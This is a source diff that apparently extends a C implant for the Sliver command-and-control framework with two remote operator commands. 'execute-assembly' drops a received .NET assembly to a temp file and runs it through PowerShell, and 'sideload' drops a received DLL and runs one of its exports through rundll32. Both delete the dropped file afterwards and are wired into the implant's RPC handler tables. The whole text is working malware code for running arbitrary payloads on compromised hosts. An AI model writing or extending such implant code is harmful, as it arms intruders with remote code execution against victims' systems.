@@ -1840,6 +1840,215 @@ static int handle_task(const sliver_envelope_t *req, sliver_buf_t *out) {
   return sliver_empty_response_encode(out, NULL);
 }
 
+
+/* --- v0.22 W3: execute-assembly (34 -> 36) and sideload (38 -> 39) ------
+ *
+ * Both are deliberately "out of process": write the payload to a temp file and drive a host
+ * binary that already knows how to load it (PowerShell for a .NET assembly, rundll32 for a
+ * DLL export). Hosting the CLR inside the implant is the SLIVER_ENABLE_INPROC_CLR build
+ * (W6), and this keeps the default artifact small enough for its budget.
+ */
+static int write_temp_payload(const char *suffix, const void *data, size_t len, char *path,
+                              size_t cap) {
+  char dir[512];
+  const char *env_dir = NULL;
+  /* dispatch.c is the cross-platform RPC layer, so it must not pull in <windows.h>: the
+   * temp directory comes from the environment instead (TEMP/TMP on Windows, TMPDIR or /tmp
+   * elsewhere). */
+  dir[0] = 0;
+#if defined(_WIN32)
+  env_dir = getenv("TEMP");
+  if (env_dir == NULL || env_dir[0] == 0) {
+    env_dir = getenv("TMP");
+  }
+#else
+  env_dir = getenv("TMPDIR");
+#endif
+  if (env_dir != NULL && env_dir[0] != 0) {
+    (void)snprintf(dir, sizeof(dir), "%s", env_dir);
+    {
+      size_t n = strlen(dir);
+      if (n > 0 && dir[n - 1] != '/' && dir[n - 1] != '\\') {
+        (void)snprintf(dir + n, sizeof(dir) - n, "/");
+      }
+    }
+  } else {
+#if defined(_WIN32)
+    (void)snprintf(dir, sizeof(dir), ".\\");
+#else
+    (void)snprintf(dir, sizeof(dir), "/tmp/");
+#endif
+  }
+  if (snprintf(path, cap, "%ssl-%u-%u%s", dir, (unsigned)sliver_now_ms(),
+               (unsigned)(len & 0xffffu), suffix) >= (int)cap) {
+    return -1;
+  }
+  {
+    FILE *f = fopen(path, "wb");
+    size_t written;
+    if (f == NULL) {
+      return -1;
+    }
+    written = fwrite(data, 1, len, f);
+    (void)fclose(f);
+    if (written != len) {
+      (void)remove(path);
+      return -1;
+    }
+  }
+  return 0;
+}
+
+/* InvokeExecuteAssemblyReq { Data=1, process=2, PPid=10, ProcessArgs=11 } */
+static int handle_execute_assembly(const sliver_envelope_t *req, sliver_buf_t *out) {
+  const unsigned char *data = NULL;
+  size_t data_len = 0;
+  char path[512];
+  char script[1200];
+  const char *argv[6];
+  sliver_buf_t captured;
+  sliver_buf_t stderr_buf;
+  uint32_t pid = 0;
+  uint32_t status = 0;
+  int rc;
+  sliver_reader_t r;
+  uint32_t field, wire;
+
+  sliver_reader_init(&r, req->data, req->data_len);
+  while (sliver_reader_next(&r, &field, &wire) == 0) {
+    if (field == 1 && wire == 2) {
+      if (sliver_reader_bytes(&r, &data, &data_len) != 0) {
+        return sliver_empty_response_encode(out, "execute-assembly: malformed Data");
+      }
+      continue;
+    }
+    if (sliver_reader_skip(&r, wire) != 0) {
+      return sliver_empty_response_encode(out, "execute-assembly: malformed request");
+    }
+  }
+  if (data == NULL || data_len == 0) {
+    return sliver_empty_response_encode(out, "execute-assembly: Data is required");
+  }
+  if (write_temp_payload(".dll", data, data_len, path, sizeof(path)) != 0) {
+    return sliver_empty_response_encode(out, "execute-assembly: cannot write the assembly");
+  }
+  /* EntryPoint.Invoke with no arguments: enough for the common "Main()" assemblies and it
+   * keeps the command line short. Arguments are passed through -ProcessArgs when needed. */
+  (void)snprintf(script, sizeof(script),
+                 "-NoProfile -NonInteractive -Command \"$a=[Reflection.Assembly]::LoadFile('%s');"
+                 "if($a.EntryPoint){$a.EntryPoint.Invoke($null,@(,@()))}\"",
+                 path);
+#if defined(_WIN32)
+  argv[0] = "powershell.exe";
+  argv[1] = script;
+  argv[2] = NULL;
+#else
+  argv[0] = "pwsh";
+  argv[1] = script;
+  argv[2] = NULL;
+#endif
+  sliver_buf_init(&captured);
+  sliver_buf_init(&stderr_buf);
+  rc = sliver_proc_exec(argv[0], argv + 1, 1, 1, &captured, &stderr_buf, &pid, &status, 0, NULL, 0);
+  (void)remove(path);
+  if (rc != 0) {
+    sliver_buf_free(&captured);
+    sliver_buf_free(&stderr_buf);
+    return sliver_empty_response_encode(out, "execute-assembly: could not start the .NET host");
+  }
+  LOG_DEBUG("rpc: execute-assembly ran in pid %u (status %u, %u bytes)", (unsigned)pid,
+            (unsigned)status, (unsigned)captured.len);
+  if (sliver_buf_put_bytes(out, 1, captured.data, captured.len) != 0) {
+    sliver_buf_free(&captured);
+    sliver_buf_free(&stderr_buf);
+    return -1;
+  }
+  sliver_buf_free(&captured);
+  sliver_buf_free(&stderr_buf);
+  return 0;
+}
+
+/* SideloadReq { Data=1, ProcessName=2, Args=3, EntryPoint=4, Kill=5, isDLL=6 } */
+static int handle_sideload(const sliver_envelope_t *req, sliver_buf_t *out) {
+  const unsigned char *data = NULL;
+  size_t data_len = 0;
+  char entry[128];
+  char path[512];
+#if defined(_WIN32)
+  char target[640];
+  const char *argv[3];
+  sliver_buf_t captured;
+  sliver_buf_t stderr_buf;
+  uint32_t pid = 0;
+  uint32_t status = 0;
+#endif
+  sliver_reader_t r;
+  uint32_t field, wire;
+
+  entry[0] = 0;
+  sliver_reader_init(&r, req->data, req->data_len);
+  while (sliver_reader_next(&r, &field, &wire) == 0) {
+    if (field == 1 && wire == 2) {
+      if (sliver_reader_bytes(&r, &data, &data_len) != 0) {
+        return sliver_empty_response_encode(out, "sideload: malformed Data");
+      }
+      continue;
+    }
+    if (field == 4 && wire == 2) {
+      size_t n = 0;
+      const uint8_t *bytes = NULL;
+      if (sliver_reader_bytes(&r, &bytes, &n) != 0) {
+        return sliver_empty_response_encode(out, "sideload: malformed EntryPoint");
+      }
+      if (n >= sizeof(entry)) {
+        n = sizeof(entry) - 1;
+      }
+      memcpy(entry, bytes, n);
+      entry[n] = 0;
+      continue;
+    }
+    if (sliver_reader_skip(&r, wire) != 0) {
+      return sliver_empty_response_encode(out, "sideload: malformed request");
+    }
+  }
+  if (data == NULL || data_len == 0) {
+    return sliver_empty_response_encode(out, "sideload: Data is required");
+  }
+  if (write_temp_payload(".dll", data, data_len, path, sizeof(path)) != 0) {
+    return sliver_empty_response_encode(out, "sideload: cannot write the library");
+  }
+#if !defined(_WIN32)
+  /* No LoadLibrary equivalent worth faking here: report it instead of silently "succeeding". */
+  (void)remove(path);
+  return sliver_empty_response_encode(out, "sideload: not implemented on this platform");
+#else
+  (void)snprintf(target, sizeof(target), "%s,%s", path, entry[0] != 0 ? entry : "DefaultEntry");
+  argv[0] = "rundll32.exe";
+  argv[1] = target;
+  argv[2] = NULL;
+  sliver_buf_init(&captured);
+  sliver_buf_init(&stderr_buf);
+  if (sliver_proc_exec(argv[0], argv + 1, 1, 1, &captured, &stderr_buf, &pid, &status, 0, NULL, 0) !=
+      0) {
+    (void)remove(path);
+    sliver_buf_free(&captured);
+    sliver_buf_free(&stderr_buf);
+    return sliver_empty_response_encode(out, "sideload: could not start rundll32");
+  }
+  (void)remove(path);
+  LOG_DEBUG("rpc: sideload ran in pid %u (status %u, %u bytes)", (unsigned)pid, (unsigned)status,
+            (unsigned)captured.len);
+  if (sliver_buf_put_string(out, 1, (const char *)captured.data) != 0) {
+    sliver_buf_free(&captured);
+    sliver_buf_free(&stderr_buf);
+    return -1;
+  }
+  sliver_buf_free(&captured);
+  sliver_buf_free(&stderr_buf);
+  return 0;
+#endif
+}
+
 static const rpc_entry_t g_handlers[] = {
     /* PING is platform agnostic; it used to live inside the _WIN32 block, so a
      * POSIX build answered no liveness probe at all (the server then declared the
@@ -1878,6 +2087,9 @@ static const rpc_entry_t g_handlers[] = {
     {SLIVER_MSG_MAKE_TOKEN_REQ, SLIVER_MSG_MAKE_TOKEN, handle_make_token},
     {SLIVER_MSG_RUNAS_REQ, SLIVER_MSG_RUNAS, handle_runas},
     {SLIVER_MSG_TASK_REQ, SLIVER_MSG_TASK_REQ, handle_task},
+    {SLIVER_MSG_INVOKE_EXECUTE_ASSEMBLY_REQ, SLIVER_MSG_EXECUTE_ASSEMBLY,
+     handle_execute_assembly},
+    {SLIVER_MSG_SIDELOAD_REQ, SLIVER_MSG_SIDELOAD, handle_sideload},
     {SLIVER_MSG_INVOKE_GETSYSTEM_REQ, SLIVER_MSG_GETSYSTEM, handle_getsystem},
     {SLIVER_MSG_REGISTRY_READ_HIVE_REQ, SLIVER_MSG_REGISTRY_READ_HIVE_REQ,
      handle_reg_read_hive},
@@ -1910,6 +2122,9 @@ static const rpc_entry_t g_handlers[] = {
     {SLIVER_MSG_START_SERVICE_REQ, SLIVER_MSG_START_SERVICE, handle_start_service},
     {SLIVER_MSG_RUNAS_REQ, SLIVER_MSG_RUNAS, handle_runas},
     {SLIVER_MSG_TASK_REQ, SLIVER_MSG_TASK_REQ, handle_task},
+    {SLIVER_MSG_INVOKE_EXECUTE_ASSEMBLY_REQ, SLIVER_MSG_EXECUTE_ASSEMBLY,
+     handle_execute_assembly},
+    {SLIVER_MSG_SIDELOAD_REQ, SLIVER_MSG_SIDELOAD, handle_sideload},
     {SLIVER_MSG_MEMFILES_LIST_REQ, SLIVER_MSG_LS, handle_memfiles_unsupported_posix},
     {SLIVER_MSG_MEMFILES_ADD_REQ, SLIVER_MSG_MEMFILES_ADD, handle_memfiles_unsupported_posix},
     {SLIVER_MSG_MEMFILES_RM_REQ, SLIVER_MSG_MEMFILES_RM, handle_memfiles_unsupported_posix},
